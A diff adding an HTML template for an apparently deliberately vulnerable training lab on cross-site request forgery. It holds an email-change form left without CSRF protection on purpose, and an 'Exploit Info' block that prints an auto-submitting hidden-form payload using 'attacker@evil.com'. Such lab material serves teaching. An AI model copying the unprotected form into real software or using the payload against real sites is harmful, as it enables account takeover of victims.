@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html xmlns:th="http://www.thymeleaf.org">
+
+<head>
+    <title>CSRF</title>
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css">
+</head>
+
+<body>
+    <div class="container mt-5">
+        <h2>Cross-Site Request Forgery (CSRF)</h2>
+        <p>This form simulates changing your email address. It has no CSRF protection.</p>
+        <p><strong>Goal:</strong> Create a malicious page that submits this form automatically when a victim visits it.
+        </p>
+
+        <div class="alert alert-warning">
+            Currently logged in (simulated) as <strong>user1</strong>. Check the database or SQLi page to see the email
+            change!
+        </div>
+
+        <form action="/vuln/csrf/change-email" method="post">
+            <div class="input-group mb-3">
+                <input type="email" name="email" class="form-control" placeholder="New Email">
+                <button class="btn btn-danger" type="submit">Change Email</button>
+            </div>
+        </form>
+
+        <div th:if="${msg}" class="alert alert-success" th:text="${msg}"></div>
+
+        <hr>
+        <h4>Exploit Info</h4>
+        <p>An attacker could host a page with a hidden form submitting to this endpoint.</p>
+        <code>
+        &lt;form action="http://localhost:8080/vuln/csrf/change-email" method="POST"&gt;<br>
+        &lt;input type="hidden" name="email" value="attacker@evil.com"&gt;<br>
+        &lt;/form&gt;<br>
+        &lt;script&gt;document.forms[0].submit();&lt;/script&gt;
+    </code>
+
+        <br><br>
+        <a href="/" class="btn btn-secondary mt-3">Back to Home</a>
+    </div>
+</body>
+
+</html>
